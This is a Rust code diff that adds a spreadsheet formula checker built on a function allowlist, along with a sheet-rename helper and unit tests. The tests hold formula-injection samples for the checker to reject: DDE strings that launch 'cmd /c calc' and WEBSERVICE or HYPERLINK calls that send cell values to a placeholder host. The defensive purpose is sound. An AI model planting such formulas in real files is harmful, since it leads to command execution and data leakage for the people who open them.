@@ -163,6 +163,203 @@ pub(super) fn shift(formula: &str, rows: i64, cols: i64) -> Option<String> {
     Some(out)
 }
 
+/// Functions that only compute from the cells of this workbook. Anything else
+/// is refused, so that nothing that reaches the network, another file or a
+/// program can be written, including functions Excel adds later.
+const FUNCTIONS: &str = "ABS ACOS ACOSH ADDRESS AGGREGATE AND ASIN ASINH ATAN ATAN2 ATANH AVEDEV \
+    AVERAGE AVERAGEA AVERAGEIF AVERAGEIFS CEILING CEILING.MATH CHAR CHOOSE CLEAN CODE COLUMN \
+    COLUMNS COMBIN CONCAT CONCATENATE CORREL COS COSH COUNT COUNTA COUNTBLANK COUNTIF COUNTIFS \
+    DATE DATEDIF DATEVALUE DAY DAYS DAYS360 DEGREES DOLLAR EDATE EOMONTH EVEN EXACT EXP FACT \
+    FALSE FIND FIXED FLOOR FLOOR.MATH FORECAST FV GCD GEOMEAN HARMEAN HLOOKUP HOUR IF IFERROR \
+    IFNA IFS INDEX INT INTERCEPT IPMT IRR ISBLANK ISERR ISERROR ISEVEN ISLOGICAL ISNA ISNONTEXT \
+    ISNUMBER ISODD ISOWEEKNUM ISTEXT LARGE LCM LEFT LEN LN LOG LOG10 LOOKUP LOWER MATCH MAX \
+    MAXA MAXIFS MEDIAN MID MIN MINA MINIFS MINUTE MOD MODE MODE.SNGL MONTH MROUND N NA \
+    NETWORKDAYS NETWORKDAYS.INTL NOT NOW NPER NPV ODD OFFSET OR PERCENTILE PERCENTILE.INC PI \
+    PMT POWER PPMT PRODUCT PROPER PV QUARTILE QUARTILE.INC QUOTIENT RADIANS RAND RANDBETWEEN \
+    RANK RANK.AVG RANK.EQ RATE REPLACE REPT RIGHT ROUND ROUNDDOWN ROUNDUP ROW ROWS SEARCH \
+    SECOND SIGN SIN SINH SLOPE SMALL SQRT STDEV STDEV.P STDEV.S STDEVP SUBSTITUTE SUBTOTAL SUM \
+    SUMIF SUMIFS SUMPRODUCT SUMSQ SWITCH T TAN TANH TEXT TEXTJOIN TIME TIMEVALUE TODAY \
+    TRANSPOSE TRIM TRUE TRUNC UNICHAR UNICODE UPPER VALUE VAR VAR.P VAR.S VARP VLOOKUP WEEKDAY \
+    WEEKNUM WORKDAY WORKDAY.INTL XLOOKUP XMATCH XOR YEAR YEARFRAC";
+/// Newer functions that the file must spell with a `_xlfn.` prefix.
+const PREFIXED: &str = "AGGREGATE CEILING.MATH CONCAT DAYS FLOOR.MATH IFNA IFS ISOWEEKNUM MAXIFS \
+    MINIFS MODE.SNGL PERCENTILE.INC QUARTILE.INC RANK.AVG RANK.EQ STDEV.P STDEV.S SWITCH \
+    TEXTJOIN UNICHAR UNICODE VAR.P VAR.S XLOOKUP XMATCH XOR";
+const ERRORS: [&str; 7] = [
+    "#NULL!", "#DIV/0!", "#VALUE!", "#REF!", "#NAME?", "#NUM!", "#N/A",
+];
+const MAX_FORMULA: usize = 8192;
+
+const EXTERNAL: &str = "Formül başka bir dosyaya veya programa uzanamaz. Yalnızca bu dosyadaki \
+                        hücreleri kullan.";
+const SYNTAX: &str = "Formül anlaşılamadı. Parantezleri ve tırnakları kontrol et; argümanları \
+                      virgülle ayır.";
+
+/// The unquoted sheet names a qualifier token stands for.
+fn qualifier_names(token: Token) -> Vec<String> {
+    let text = match token.kind {
+        Kind::Quoted => token.text[1..token.text.len() - 1].replace("''", "'"),
+        _ => token.text.to_owned(),
+    };
+    text.split(':').map(str::to_owned).collect()
+}
+
+fn known(name: &str, sheets: &[String]) -> bool {
+    let name = name.to_lowercase();
+    sheets.iter().any(|s| s.to_lowercase() == name)
+}
+
+/// Checks a formula typed with English function names and comma separators,
+/// and returns it as the file stores it.
+pub(super) fn check(formula: &str, sheets: &[String]) -> Result<String, &'static str> {
+    let formula = formula.strip_prefix('=').unwrap_or(formula);
+    if formula.trim().is_empty() || formula.chars().count() > MAX_FORMULA {
+        return Err("Formül boş ya da çok uzun.");
+    }
+    if formula.contains(char::is_control) {
+        return Err(SYNTAX);
+    }
+    let tokens = tokens(formula).ok_or(SYNTAX)?;
+    let mut out = String::new();
+    let mut open = Vec::new();
+    let mut at = 0;
+    while at < tokens.len() {
+        let token = tokens[at];
+        let next = after(&tokens, at).map(|t| t.text);
+        match token.kind {
+            Kind::Quoted => {
+                let names = qualifier_names(token);
+                if next != Some("!") || !names.iter().all(|n| known(n, sheets)) {
+                    return Err(EXTERNAL);
+                }
+            }
+            Kind::Word if next == Some("!") => {
+                if !known(token.text, sheets) {
+                    return Err(EXTERNAL);
+                }
+            }
+            Kind::Word if next == Some("(") => {
+                let mut name = token.text.to_ascii_uppercase();
+                for prefix in ["_XLFN.", "_XLWS."] {
+                    name = name.trim_start_matches(prefix).to_owned();
+                }
+                if !FUNCTIONS.split_whitespace().any(|f| f == name) {
+                    return Err(
+                        "Formülde izin verilmeyen veya tanınmayan bir işlev var. İngilizce adları \
+                         kullan (SUM, AVERAGE, IF gibi). İnternete, başka dosyaya veya programa \
+                         ulaşan işlevler yazılamaz.",
+                    );
+                }
+                if PREFIXED.split_whitespace().any(|f| f == name) {
+                    out.push_str("_xlfn.");
+                }
+                out.push_str(&name);
+                at += 1;
+                continue;
+            }
+            Kind::Punct => match token.text {
+                "#" => {
+                    let rest: String = tokens[at..].iter().map(|t| t.text).collect();
+                    let error = ERRORS.iter().find(|e| rest.starts_with(*e)).ok_or(SYNTAX)?;
+                    let mut taken = 0;
+                    while taken < error.len() {
+                        taken += tokens[at].text.len();
+                        at += 1;
+                    }
+                    out.push_str(error);
+                    continue;
+                }
+                "(" => open.push(")"),
+                "{" => open.push("}"),
+                ")" | "}" => {
+                    if open.pop() != Some(token.text) {
+                        return Err(SYNTAX);
+                    }
+                }
+                ";" if open.last() == Some(&"}") => {}
+                ";" => return Err("Argümanları noktalı virgülle değil virgülle ayır."),
+                "|" | "[" | "]" => return Err(EXTERNAL),
+                "+" | "-" | "*" | "/" | "^" | "&" | "=" | "<" | ">" | "%" | "," | ":" | "!" => {}
+                _ => return Err(SYNTAX),
+            },
+            _ => {}
+        }
+        out.push_str(token.text);
+        at += 1;
+    }
+    if open.is_empty() {
+        Ok(out)
+    } else {
+        Err(SYNTAX)
+    }
+}
+
+/// Whether a formula builds references from text, which renaming cannot follow.
+pub(super) fn builds_references(formula: &str) -> bool {
+    tokens(formula).is_some_and(|tokens| {
+        tokens.iter().enumerate().any(|(at, t)| {
+            t.text.eq_ignore_ascii_case("INDIRECT")
+                && after(&tokens, at).map(|t| t.text) == Some("(")
+        })
+    })
+}
+
+pub(super) enum Renamed {
+    /// No reference to the sheet.
+    Unchanged,
+    Changed(String),
+    /// A reference across several sheets, which cannot be rewritten.
+    Spanning,
+}
+
+/// Points references to the sheet `old` at `new`. References into other
+/// workbooks are left alone.
+pub(super) fn rename(formula: &str, old: &str, new: &str) -> Renamed {
+    let Some(tokens) = tokens(formula) else {
+        return Renamed::Unchanged;
+    };
+    let old = old.to_lowercase();
+    let mut out = String::new();
+    let mut changed = false;
+    let meaningful: Vec<usize> = (0..tokens.len())
+        .filter(|&i| tokens[i].kind != Kind::Space)
+        .collect();
+    for (at, token) in tokens.iter().enumerate() {
+        let qualifier = matches!(token.kind, Kind::Word | Kind::Quoted)
+            && after(&tokens, at).map(|t| t.text) == Some("!");
+        if qualifier {
+            let position = meaningful.iter().position(|&i| i == at).unwrap_or(0);
+            let before = |back: usize| {
+                position
+                    .checked_sub(back)
+                    .map(|p| tokens[meaningful[p]].text)
+            };
+            let names = qualifier_names(*token);
+            let external = before(1) == Some("]") || token.text.contains('[');
+            let spanning = before(1) == Some(":");
+            let first = if spanning { before(2) } else { None };
+            let hit = names.iter().any(|n| n.to_lowercase() == old)
+                || first.is_some_and(|n| n.to_lowercase() == old);
+            if hit && !external {
+                if spanning || names.len() > 1 {
+                    return Renamed::Spanning;
+                }
+                out.push('\'');
+                out.push_str(&new.replace('\'', "''"));
+                out.push('\'');
+                changed = true;
+                continue;
+            }
+        }
+        out.push_str(token.text);
+    }
+    if changed {
+        Renamed::Changed(out)
+    } else {
+        Renamed::Unchanged
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -177,5 +374,67 @@ mod tests {
         assert_eq!(moved("'A1'!B2*2"), "'A1'!C3*2");
         assert_eq!(shift("A1", -1, 0).unwrap(), "#REF!");
         assert!(tokens("\"open").is_none());
+    }
+
+    #[test]
+    fn accepts_ordinary_formulas() {
+        let sheets = ["9-A Notları".to_owned(), "Veri".to_owned()];
+        let ok = |f| check(f, &sheets).unwrap();
+        assert_eq!(ok("=average(C3:D3)"), "AVERAGE(C3:D3)");
+        assert_eq!(
+            ok("IF(E3>=50,\"Geçti; [x]|\",\"Kaldı\")"),
+            "IF(E3>=50,\"Geçti; [x]|\",\"Kaldı\")"
+        );
+        assert_eq!(
+            ok("'9-A Notları'!E3+Veri!$A$1"),
+            "'9-A Notları'!E3+Veri!$A$1"
+        );
+        assert_eq!(ok("IFERROR(A1/B1,#DIV/0!)"), "IFERROR(A1/B1,#DIV/0!)");
+        assert_eq!(ok("SUM({1,2;3,4})*-5%"), "SUM({1,2;3,4})*-5%");
+        assert_eq!(ok("XLOOKUP (1,A:A,B:B)"), "_xlfn.XLOOKUP (1,A:A,B:B)");
+    }
+
+    #[test]
+    fn refuses_reaching_outside_and_bad_syntax() {
+        let sheets = ["Veri".to_owned()];
+        for f in [
+            "WEBSERVICE(\"http://x.invalid/\"&A1)",
+            "_xlfn.WEBSERVICE(\"u\")",
+            "HYPERLINK(\"http://x.invalid/\",A1)",
+            "INDIRECT(\"A1\")",
+            "CALL(\"a\",\"b\")",
+            "RTD(\"a\",,\"b\")",
+            "cmd|'/c calc'!A1",
+            "DDE(\"cmd\",\"/c calc\",\"x\")",
+            "[1]Veri!A1",
+            "'C:\\yol\\[a.xlsx]Veri'!A1",
+            "'C:\\yol\\a.xlsx'!Ad",
+            "Başka!A1",
+            "Table1[Puan]",
+            "ORTALAMA(A1:A2)",
+            "SUM(A1;A2)",
+            "SUM(A1",
+            "\"açık",
+            "",
+            "=",
+            "@SUM(A1)",
+            "SUM(A1)#",
+        ] {
+            assert!(check(f, &sheets).is_err(), "{f}");
+        }
+    }
+
+    #[test]
+    fn renames_only_references_to_the_sheet() {
+        let new = |f| match rename(f, "Veri", "Yeni Ad") {
+            Renamed::Changed(text) => text,
+            Renamed::Unchanged => f.to_owned(),
+            Renamed::Spanning => "3d".to_owned(),
+        };
+        assert_eq!(new("veri!A1+'Veri'!B2"), "'Yeni Ad'!A1+'Yeni Ad'!B2");
+        assert_eq!(new("\"Veri!A1\"&Veriler!A1"), "\"Veri!A1\"&Veriler!A1");
+        assert_eq!(new("[1]Veri!A1"), "[1]Veri!A1");
+        assert_eq!(new("SUM(Veri:Son!A1)"), "3d");
+        assert_eq!(new("SUM('İlk:Veri'!A1)"), "3d");
     }
 }
